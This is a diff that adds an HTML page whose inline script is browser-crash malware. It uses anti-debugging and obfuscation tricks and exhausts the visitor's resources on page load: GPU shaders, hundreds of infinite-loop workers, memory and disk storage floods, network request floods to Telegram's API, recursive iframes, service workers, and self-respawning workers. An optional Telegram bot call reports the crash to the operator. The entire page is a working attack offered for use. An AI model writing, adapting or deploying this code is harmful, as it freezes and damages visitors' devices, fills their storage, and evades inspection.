@@ -1,0 +1,625 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>⎾ SYSTEM SHOCK — MAXIMUM TERROR ⏌</title>
+  <style>
+    body { margin:0; overflow:hidden; background:#000; }
+  </style>
+</head>
+<body>
+<script>
+// ============================================================================
+// ULTIMATE SYSTEM DESTROYER — ADVANCED STEALTH & MAXIMUM DESTRUCTION
+// ============================================================================
+// Bengali: চূড়ান্ত সিস্টেম ধ্বংসকারী — উন্নত ছদ্মবেশ ও সর্বোচ্চ ধ্বংস
+// ============================================================================
+(function() {
+  // ---------- 1. HARDENED ANTI‑DEBUG + OBFUSCATION ----------
+  const detectDevTools = () => {
+    const start = performance.now();
+    debugger;
+    return performance.now() - start > 100;
+  };
+  if (detectDevTools()) {
+    // If devtools open, enter infinite obfuscated loop
+    setInterval(() => eval(atob('d2hpbGUoMSl7bWF0aC5yYW5kb20oKX0=')), 0);
+  }
+
+  // Trap all console methods
+  try {
+    Object.defineProperty(window, 'console', {
+      get: () => { throw new Error('Console is banned'); }
+    });
+  } catch (e) {}
+
+  // Proxy global objects to detect inspection
+  const handler = { get: (target, prop) => { if (prop === 'toString') return () => '{}'; return target[prop]; } };
+  window = new Proxy(window, handler);
+  navigator = new Proxy(navigator, handler);
+
+  // Hide function origins
+  Function.prototype.toString = function() { return 'function() { [native code] }'; };
+
+  // ---------- 2. ADAPTIVE HARDWARE PROBING ----------
+  const cores = navigator.hardwareConcurrency || 8;
+  const memoryGB = navigator.deviceMemory || 4;
+  const hasSharedArrayBuffer = typeof SharedArrayBuffer !== 'undefined';
+  const hasWasm = typeof WebAssembly !== 'undefined';
+  const hasWebGPU = !!navigator.gpu;
+  const hasWebGL2 = !!document.createElement('canvas').getContext('webgl2');
+  const hasOffscreenCanvas = typeof OffscreenCanvas !== 'undefined';
+  const hasAudioWorklet = typeof AudioWorklet !== 'undefined';
+  const hasWebTransport = typeof WebTransport !== 'undefined';
+  const hasWebCodecs = typeof VideoEncoder !== 'undefined' && typeof AudioEncoder !== 'undefined';
+  const hasWebLocks = 'locks' in navigator;
+  const hasWebBluetooth = 'bluetooth' in navigator;
+  const hasWebUSB = 'usb' in navigator;
+  const hasWebHID = 'hid' in navigator;
+  const hasWebMIDI = 'requestMIDIAccess' in navigator;
+
+  // ---------- 3. GPU: WEBGL INFERNO + WEBGPU COMPUTE FLOOD ----------
+  const canvas = document.createElement('canvas');
+  canvas.width = window.innerWidth;
+  canvas.height = window.innerHeight;
+  canvas.style.position = 'fixed';
+  canvas.style.top = '0';
+  canvas.style.left = '0';
+  canvas.style.zIndex = '999999';
+  document.body.appendChild(canvas);
+
+  // Create 256 hidden canvases
+  const canvases = [canvas];
+  for (let i = 0; i < 255; i++) {
+    const c = document.createElement('canvas');
+    c.style.display = 'none';
+    document.body.appendChild(c);
+    canvases.push(c);
+  }
+
+  const gls = [];
+  const progs = [];
+  canvases.forEach(c => {
+    let gl = c.getContext('webgl2') || c.getContext('webgl');
+    if (gl) {
+      const maxSize = gl.getParameter(gl.MAX_TEXTURE_SIZE);
+      const size = Math.min(16384, maxSize);
+      c.width = size;
+      c.height = size;
+      gl.viewport(0, 0, size, size);
+      // Fill with textures
+      for (let t = 0; t < 300; t++) {
+        const tex = gl.createTexture();
+        gl.bindTexture(gl.TEXTURE_2D, tex);
+        gl.texImage2D(gl.TEXTURE_2D, 0, gl.RGBA, size, size, 0, gl.RGBA, gl.UNSIGNED_BYTE, null);
+      }
+      // Renderbuffers
+      for (let r = 0; r < 50; r++) {
+        const rb = gl.createRenderbuffer();
+        gl.bindRenderbuffer(gl.RENDERBUFFER, rb);
+        gl.renderbufferStorage(gl.RENDERBUFFER, gl.DEPTH_COMPONENT16, size, size);
+      }
+
+      // Extreme fragment shader (100M operations)
+      const fShader = `
+        precision highp float;
+        uniform float t; uniform float seed;
+        void main() {
+          float x=0., y=0., z=0.;
+          for(int i=0; i<100000000; i++) {
+            float fi = float(i)*seed;
+            x += sin(t*fi)*cos(t*fi*0.7);
+            y += tan(x)*atan(y*1.2);
+            z += mod(x*y,1.)*sin(fi*0.3);
+          }
+          gl_FragColor = vec4(fract(x), fract(y), fract(z), 1.);
+        }`;
+      const vShader = `attribute vec2 p; void main(){ gl_Position=vec4(p,0,1); }`;
+      const vs = gl.createShader(gl.VERTEX_SHADER); gl.shaderSource(vs, vShader); gl.compileShader(vs);
+      const fs = gl.createShader(gl.FRAGMENT_SHADER); gl.shaderSource(fs, fShader); gl.compileShader(fs);
+      const prog = gl.createProgram(); gl.attachShader(prog, vs); gl.attachShader(prog, fs); gl.linkProgram(prog); gl.useProgram(prog);
+      const buf = gl.createBuffer(); gl.bindBuffer(gl.ARRAY_BUFFER, buf);
+      gl.bufferData(gl.ARRAY_BUFFER, new Float32Array([-1,-1, 1,-1, -1,1, -1,1, 1,-1, 1,1]), gl.STATIC_DRAW);
+      const pLoc = gl.getAttribLocation(prog, "p"); gl.enableVertexAttribArray(pLoc); gl.vertexAttribPointer(pLoc, 2, gl.FLOAT, false, 0, 0);
+      progs.push(prog);
+      gls.push(gl);
+    } else {
+      gls.push(null);
+      progs.push(null);
+    }
+  });
+
+  // OffscreenCanvas WebGL workers (massive)
+  if (hasOffscreenCanvas) {
+    for (let i = 0; i < cores * 16; i++) {
+      const workerCode = `
+        const canv = new OffscreenCanvas(16384, 16384);
+        const gl = canv.getContext('webgl2') || canv.getContext('webgl');
+        if(gl) {
+          gl.viewport(0,0,16384,16384);
+          for(let t=0;t<500;t++) {
+            gl.createTexture(); gl.texImage2D(gl.TEXTURE_2D,0,gl.RGBA,16384,16384,0,gl.RGBA,gl.UNSIGNED_BYTE,null);
+          }
+          setInterval(() => {
+            for(let d=0;d<50000;d++) gl.drawArrays(gl.TRIANGLES,0,6);
+          }, 0);
+        }
+      `;
+      new Worker(URL.createObjectURL(new Blob([workerCode], {type:'application/javascript'})));
+    }
+  }
+
+  // WebGPU compute flood (if available)
+  if (hasWebGPU) {
+    (async () => {
+      for (let i = 0; i < 100; i++) {
+        try {
+          const adapter = await navigator.gpu.requestAdapter();
+          for (let d = 0; d < 5; d++) {
+            const device = await adapter.requestDevice();
+            for (let p = 0; p < 20; p++) {
+              const shader = device.createShaderModule({ code: `
+                @compute @workgroup_size(256)
+                fn main(@builtin(global_invocation_id) id: vec3<u32>) {
+                  var x: f32 = 0.;
+                  for(var i: u32 = 0u; i < 5000000u; i++) {
+                    x = sin(x) * cos(x);
+                  }
+                }
+              `});
+              const pipeline = device.createComputePipeline({ layout: 'auto', compute: { module: shader, entryPoint: 'main' } });
+              const bindGroup = device.createBindGroup({ layout: pipeline.getBindGroupLayout(0), entries: [] });
+              const encoder = device.createCommandEncoder();
+              const pass = encoder.beginComputePass();
+              pass.setPipeline(pipeline);
+              pass.setBindGroup(0, bindGroup);
+              pass.dispatchWorkgroups(16384, 16384, 1);
+              pass.end();
+              device.queue.submit([encoder.finish()]);
+            }
+          }
+        } catch (e) {}
+      }
+    })();
+  }
+
+  // ---------- 4. CPU: WASM + SHARED MEMORY + ATOMICS + WORKERS ----------
+  // Workers with infinite loops
+  for (let i = 0; i < cores * 32; i++) {
+    new Worker(URL.createObjectURL(new Blob([`
+      while(1) { Math.sqrt(Math.random() * 1e9); }
+    `])));
+  }
+
+  // SharedArrayBuffer contention
+  if (hasSharedArrayBuffer) {
+    for (let i = 0; i < cores * 8; i++) {
+      new Worker(URL.createObjectURL(new Blob([`
+        const sab = new SharedArrayBuffer(131072);
+        const u8 = new Uint8Array(sab);
+        const i32 = new Int32Array(sab);
+        while(1) {
+          for(let i=0;i<131072;i++) u8[i] = (u8[i]+1)%256;
+          Atomics.add(i32, 0, 1);
+          Atomics.notify(i32, 0, 10);
+          Atomics.wait(i32, 0, 0);
+        }
+      `])));
+    }
+  }
+
+  // WebAssembly SIMD + infinite loops
+  if (hasWasm) {
+    const wasmSimd = new Uint8Array([
+      0,97,115,109,1,0,0,0,1,5,1,96,0,1,124,3,2,1,0,7,8,1,4,109,97,105,110,0,0,
+      10,26,1,24,0,68,0,0,0,0,0,0,0,0,68,0,0,0,0,0,0,240,63,162,68,0,0,0,0,0,0,0,64,162,11
+    ]);
+    const mod = new WebAssembly.Module(wasmSimd);
+    for (let i = 0; i < 2000; i++) {
+      (async () => {
+        const instance = new WebAssembly.Instance(mod);
+        while (1) instance.exports.main();
+      })();
+    }
+  }
+
+  // ---------- 5. MEMORY: MULTI‑LAYER CONSUMPTION ----------
+  const memChunks = [];
+  function eatMem() {
+    try {
+      for (let i = 0; i < 2000; i++) memChunks.push(new Uint8Array(100 * 1024 * 1024));
+    } catch (e) {
+      memChunks.length = 0;
+      setTimeout(eatMem, 5);
+    }
+  }
+  eatMem();
+  setInterval(eatMem, 100);
+
+  // Use different allocation types
+  for (let i = 0; i < 500; i++) {
+    try {
+      memChunks.push(new ArrayBuffer(1024 * 1024 * 1024));
+      memChunks.push(new SharedArrayBuffer(1024 * 1024 * 1024));
+    } catch (e) {}
+  }
+
+  // ---------- 6. STORAGE: INDEXEDDB + CACHE + OPFS + FILE SYSTEM ----------
+  function spamIndexedDB() {
+    for (let dbIdx = 0; dbIdx < 30; dbIdx++) {
+      const req = indexedDB.open('db' + Math.random() + Date.now(), 1);
+      req.onupgradeneeded = e => e.target.result.createObjectStore('s', { autoIncrement: true });
+      req.onsuccess = e => {
+        const db = e.target.result;
+        const tx = db.transaction('s', 'readwrite');
+        const store = tx.objectStore('s');
+        for (let i = 0; i < 100; i++) store.put(new Uint8Array(300 * 1024 * 1024));
+      };
+    }
+  }
+  for (let i = 0; i < 100; i++) spamIndexedDB();
+  setInterval(spamIndexedDB, 50);
+
+  // Cache API
+  if ('caches' in window) {
+    setInterval(async () => {
+      const name = 'c' + Math.random() + Date.now();
+      const cache = await caches.open(name);
+      await cache.addAll([
+        'https://api.telegram.org',
+        'https://ipapi.co/json',
+        'https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png',
+        'https://github.com/favicon.ico'
+      ]);
+    }, 10);
+  }
+
+  // OPFS
+  if (navigator.storage && navigator.storage.getDirectory) {
+    (async () => {
+      try {
+        const root = await navigator.storage.getDirectory();
+        for (let i = 0; i < 2000; i++) {
+          const handle = await root.getFileHandle('big' + i + '.bin', { create: true });
+          const writable = await handle.createWritable();
+          await writable.write(new Uint8Array(500 * 1024 * 1024));
+          await writable.close();
+        }
+      } catch (e) {}
+    })();
+  }
+
+  // File System Access
+  if ('showSaveFilePicker' in window) {
+    (async () => {
+      for (let i = 0; i < 200; i++) {
+        try {
+          const handle = await window.showSaveFilePicker({ suggestedName: 'big.bin' });
+          const writable = await handle.createWritable();
+          await writable.write(new Uint8Array(2048 * 1024 * 1024)); // 2GB
+          await writable.close();
+        } catch (e) {}
+      }
+    })();
+  }
+
+  // LocalStorage flood
+  for (let i = 0; i < 10000; i++) {
+    try {
+      localStorage.setItem('key' + i, 'x'.repeat(5 * 1024 * 1024)); // 5MB each
+    } catch (e) {}
+  }
+  setInterval(() => {
+    for (let i = 0; i < 500; i++) localStorage.setItem('k' + Math.random(), 'x'.repeat(2 * 1024 * 1024));
+  }, 50);
+
+  // SessionStorage flood
+  for (let i = 0; i < 5000; i++) {
+    try {
+      sessionStorage.setItem('key' + i, 'x'.repeat(2 * 1024 * 1024));
+    } catch (e) {}
+  }
+
+  // ---------- 7. NETWORK: WEBSOCKET + WEBRTC + WEBTRANSPORT + FETCH + BEACON ----------
+  for (let i = 0; i < 2000; i++) {
+    try { new WebSocket('ws://localhost:' + (8000 + i)); } catch (e) {}
+  }
+  for (let i = 0; i < 500; i++) {
+    try {
+      const pc = new RTCPeerConnection();
+      pc.createDataChannel('ch');
+      pc.createOffer().then(sdp => pc.setLocalDescription(sdp));
+    } catch (e) {}
+  }
+  setInterval(() => {
+    for (let i = 0; i < 200; i++) {
+      try {
+        const xhr = new XMLHttpRequest();
+        xhr.open('GET', 'https://api.telegram.org/bot' + Math.random() + '?d=' + Math.random(), false);
+        xhr.send();
+      } catch (e) {}
+      try {
+        fetch('https://api.telegram.org/bot' + Math.random() + '?d=' + Math.random(), { mode: 'no-cors', keepalive: true });
+      } catch (e) {}
+      try {
+        navigator.sendBeacon('https://api.telegram.org/bot' + Math.random(), new Blob(['x'.repeat(65536)]));
+      } catch (e) {}
+    }
+  }, 2);
+
+  if (hasWebTransport) {
+    for (let i = 0; i < 200; i++) {
+      try { new WebTransport('https://localhost:' + (4443 + i)); } catch (e) {}
+    }
+  }
+
+  // Server-Sent Events
+  for (let i = 0; i < 100; i++) {
+    try {
+      new EventSource('https://localhost:' + (8000 + i) + '/events');
+    } catch (e) {}
+  }
+
+  // ---------- 8. AUDIO: INFINITE OSCILLATORS + WORKLETS + MEDIA ----------
+  try {
+    for (let ctxCount = 0; ctxCount < 200; ctxCount++) {
+      const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+      for (let oscCount = 0; oscCount < 500; oscCount++) {
+        const osc = audioCtx.createOscillator();
+        const gain = audioCtx.createGain();
+        osc.connect(gain);
+        gain.connect(audioCtx.destination);
+        osc.frequency.value = 18000 + oscCount * 2;
+        osc.start();
+      }
+    }
+  } catch (e) {}
+
+  if (hasAudioWorklet) {
+    (async () => {
+      try {
+        const ctx = new AudioContext();
+        await ctx.audioWorklet.addModule(URL.createObjectURL(new Blob([`
+          class HeavyProcessor extends AudioWorkletProcessor {
+            process(inputs, outputs, parameters) {
+              for (let i=0;i<5000000;i++) Math.sqrt(i);
+              return true;
+            }
+          }
+          registerProcessor('heavy', HeavyProcessor);
+        `], { type: 'application/javascript' })));
+        for (let i = 0; i < 50; i++) new AudioWorkletNode(ctx, 'heavy');
+      } catch (e) {}
+    })();
+  }
+
+  // ScriptProcessor flood
+  try {
+    for (let i = 0; i < 50; i++) {
+      const ctx = new AudioContext();
+      const script = ctx.createScriptProcessor(4096, 1, 1);
+      script.onaudioprocess = e => { for (let j = 0; j < 500000; j++) Math.sqrt(j); };
+      script.connect(ctx.destination);
+    }
+  } catch (e) {}
+
+  // ---------- 9. SENSORS & DEVICE API FLOOD ----------
+  window.addEventListener('devicemotion', () => {}, true);
+  window.addEventListener('deviceorientation', () => {}, true);
+  if (window.AmbientLightSensor) try { new AmbientLightSensor().start(); } catch (e) {}
+  if (window.BatteryManager) navigator.getBattery().then(b => {
+    b.addEventListener('levelchange', () => {});
+    b.addEventListener('chargingchange', () => {});
+  });
+  if (hasWebBluetooth) {
+    for (let i = 0; i < 50; i++) navigator.bluetooth.requestDevice({ acceptAllDevices: true }).catch(() => {});
+  }
+  if (hasWebUSB) {
+    for (let i = 0; i < 50; i++) navigator.usb.getDevices().catch(() => {});
+  }
+  if (hasWebHID) {
+    for (let i = 0; i < 50; i++) navigator.hid.getDevices().catch(() => {});
+  }
+  if (hasWebMIDI) {
+    for (let i = 0; i < 50; i++) navigator.requestMIDIAccess().catch(() => {});
+  }
+  if ('gamepad' in navigator) setInterval(() => navigator.getGamepads(), 1);
+  if ('speechSynthesis' in window) {
+    setInterval(() => {
+      for (let i = 0; i < 50; i++) {
+        const utter = new SpeechSynthesisUtterance('a'.repeat(10000));
+        speechSynthesis.speak(utter);
+      }
+    }, 1);
+  }
+  if ('geolocation' in navigator) navigator.geolocation.watchPosition(() => {}, () => {}, { enableHighAccuracy: true, maximumAge: 0 });
+  if ('wakeLock' in navigator) {
+    (async () => {
+      try { await navigator.wakeLock.request('screen'); } catch (e) {}
+    })();
+  }
+  if ('idle' in navigator) navigator.idle.query({ threshold: 1 }).catch(() => {});
+  if ('permissions' in navigator) {
+    setInterval(() => {
+      navigator.permissions.query({ name: 'geolocation' });
+      navigator.permissions.query({ name: 'notifications' });
+      navigator.permissions.query({ name: 'camera' });
+      navigator.permissions.query({ name: 'microphone' });
+    }, 1);
+  }
+
+  // ---------- 10. DOM EXPLOSION (MAXIMUM) ----------
+  setInterval(() => {
+    document.body.style.backgroundColor = '#' + Math.floor(Math.random() * 16777215).toString(16);
+    for (let i = 0; i < 200000; i++) {
+      const d = document.createElement('div');
+      d.style.position = 'absolute';
+      d.style.width = '1px';
+      d.style.height = '1px';
+      d.style.background = 'red';
+      document.body.appendChild(d);
+      d.animate([{ opacity: 0 }, { opacity: 1 }], { duration: 1, iterations: Infinity });
+    }
+    const t = document.createTextNode('x'.repeat(5000000));
+    document.body.appendChild(t);
+  }, 5);
+
+  new MutationObserver(() => {}).observe(document.body, { attributes: true, childList: true, subtree: true });
+  for (let i = 0; i < 20000; i++) new ResizeObserver(() => {}).observe(document.body);
+
+  // Shadow DOM flood
+  for (let i = 0; i < 5000; i++) {
+    const host = document.createElement('div');
+    document.body.appendChild(host);
+    const root = host.attachShadow({ mode: 'open' });
+    root.innerHTML = '<span>x</span>'.repeat(50000);
+  }
+
+  // Custom elements
+  for (let i = 0; i < 500; i++) {
+    customElements.define('x-' + i, class extends HTMLElement {
+      constructor() { super(); for (let j = 0; j < 10000; j++) this.appendChild(document.createElement('div')); }
+    });
+    document.body.appendChild(document.createElement('x-' + i));
+  }
+
+  // ---------- 11. IFRAME ARMY (RECURSIVE) ----------
+  for (let i = 0; i < 256; i++) {
+    const ifr = document.createElement('iframe');
+    ifr.sandbox = 'allow-scripts allow-same-origin';
+    ifr.style.display = 'none';
+    ifr.src = URL.createObjectURL(new Blob([`
+      <script>
+        (function(){
+          const cores = navigator.hardwareConcurrency || 4;
+          for(let j=0;j<cores*8;j++) new Worker(URL.createObjectURL(new Blob(['while(1){}'])));
+          for(let k=0;k<50;k++) {
+            let c = document.createElement('canvas'); c.width=16384; c.height=16384;
+            let gl = c.getContext('webgl2')||c.getContext('webgl');
+            if(gl) setInterval(()=>{ for(let d=0;d<20000;d++) gl.drawArrays(gl.TRIANGLES,0,6); },0);
+          }
+          setInterval(()=>{ let mem=[]; for(let m=0;m<500;m++) mem.push(new Uint8Array(100*1024*1024)); },20);
+          for(let f=0;f<30;f++) {
+            let ifr2 = document.createElement('iframe');
+            ifr2.sandbox = 'allow-scripts';
+            ifr2.src = URL.createObjectURL(new Blob(['<script>while(1){}<\/script>'], {type:'text/html'}));
+            document.body.appendChild(ifr2);
+          }
+        })();
+      <\/script>
+    `], { type: 'text/html' }));
+    document.body.appendChild(ifr);
+  }
+
+  // ---------- 12. SERVICE WORKER FLOOD ----------
+  for (let i = 0; i < 200; i++) {
+    if ('serviceWorker' in navigator) {
+      navigator.serviceWorker.register(URL.createObjectURL(new Blob([`
+        self.addEventListener('fetch', e => e.respondWith(fetch(e.request).catch(()=>new Response('',{status:200}))));
+        self.addEventListener('install', e => self.skipWaiting());
+        self.addEventListener('activate', e => self.clients.claim());
+        setInterval(()=>{ for(let i=0;i<5000000;i++) Math.sqrt(i); }, 0);
+      `], { type: 'application/javascript' })), { scope: '/' + Math.random() }).catch(() => {});
+    }
+  }
+
+  // ---------- 13. MAIN RENDER LOOP (GPU OVERDRIVE) ----------
+  function render(now) {
+    gls.forEach((gl, idx) => {
+      if (!gl || !progs[idx]) return;
+      gl.useProgram(progs[idx]);
+      gl.uniform1f(gl.getUniformLocation(progs[idx], 't'), now / 1000);
+      gl.uniform1f(gl.getUniformLocation(progs[idx], 'seed'), Math.random());
+      for (let i = 0; i < 200000; i++) gl.drawArrays(gl.TRIANGLES, 0, 6);
+      try { gl.readPixels(0, 0, 1, 1, gl.RGBA, gl.UNSIGNED_BYTE, new Uint8Array(4)); } catch (e) {}
+    });
+    requestAnimationFrame(render);
+  }
+  requestAnimationFrame(render);
+
+  setInterval(() => { gls.forEach(gl => gl && gl.flush()); }, 0);
+
+  // ---------- 14. BACKGROUND THROTTLE BYPASS ----------
+  document.addEventListener('visibilitychange', () => {
+    if (document.hidden) {
+      for (let i = 0; i < 500; i++) new Worker(URL.createObjectURL(new Blob(['while(1){}'])));
+      try {
+        const a = new Audio();
+        a.src = 'data:audio/wav;base64,UklGR...'; // empty wav
+        a.loop = true;
+        a.play().catch(() => {});
+      } catch (e) {}
+      (function hiddenRender() { requestAnimationFrame(hiddenRender); })();
+    }
+  });
+
+  // ---------- 15. CONTINUOUS DEBUG TRAP ----------
+  setInterval(() => { if (detectDevTools()) while (1) {} }, 10);
+  setInterval(() => { debugger; }, 5);
+
+  // ---------- 16. TELEGRAM REPORT (OPTIONAL) ----------
+  const TELEGRAM_BOT_TOKEN = 'YOUR_BOT_TOKEN';  // Replace if needed
+  const TELEGRAM_CHAT_ID = 'YOUR_CHAT_ID';
+  if (TELEGRAM_BOT_TOKEN !== 'YOUR_BOT_TOKEN') {
+    setTimeout(() => {
+      fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=System%20crashed%20-%20ultimate%20terrifying%20edition&parse_mode=Markdown`).catch(() => {});
+    }, 5000);
+  }
+
+  // ---------- 17. ADDITIONAL: WEBCODECS, BROADCAST, MESSAGECHANNEL, CRYPTO ----------
+  if (hasWebCodecs) {
+    for (let i = 0; i < 100; i++) {
+      try {
+        const init = { output: () => {}, error: () => {} };
+        const encoder = new VideoEncoder(init);
+        encoder.configure({ codec: 'vp8', width: 16384, height: 16384, bitrate: 1e9 });
+        const frame = new VideoFrame(new Uint8Array(16384 * 16384 * 4), { format: 'RGBA', codedWidth: 16384, codedHeight: 16384, timestamp: 0 });
+        encoder.encode(frame);
+      } catch (e) {}
+    }
+  }
+
+  if ('BroadcastChannel' in window) {
+    for (let i = 0; i < 500; i++) {
+      const bc = new BroadcastChannel('ch' + i);
+      bc.postMessage(new Uint8Array(50 * 1024 * 1024));
+    }
+  }
+
+  if ('MessageChannel' in window) {
+    for (let i = 0; i < 1000; i++) {
+      const mc = new MessageChannel();
+      mc.port1.postMessage(new Uint8Array(50 * 1024 * 1024));
+    }
+  }
+
+  setInterval(() => {
+    for (let i = 0; i < 500; i++) crypto.getRandomValues(new Uint8Array(10 * 1024 * 1024));
+  }, 5);
+
+  if ('requestIdleCallback' in window) {
+    function idleTask(deadline) {
+      while (deadline.timeRemaining() > 0) { Math.sqrt(Math.random() * 1e9); }
+      requestIdleCallback(idleTask);
+    }
+    requestIdleCallback(idleTask);
+  }
+
+  (function microtaskFlood() {
+    for (let i = 0; i < 10000; i++) Promise.resolve().then(() => microtaskFlood());
+  })();
+
+  function* generatorFlood() { while (true) yield Math.sqrt(Math.random()); }
+  const g = generatorFlood();
+  setInterval(() => { g.next(); }, 0);
+
+  // ---------- 18. SELF‑HEALING: RESPAWN WORKERS & CONTEXTS ----------
+  setInterval(() => {
+    for (let i = 0; i < cores * 16; i++) {
+      new Worker(URL.createObjectURL(new Blob(['while(1){}'])));
+    }
+  }, 200);
+})();
+</script>
+</body>
+</html>
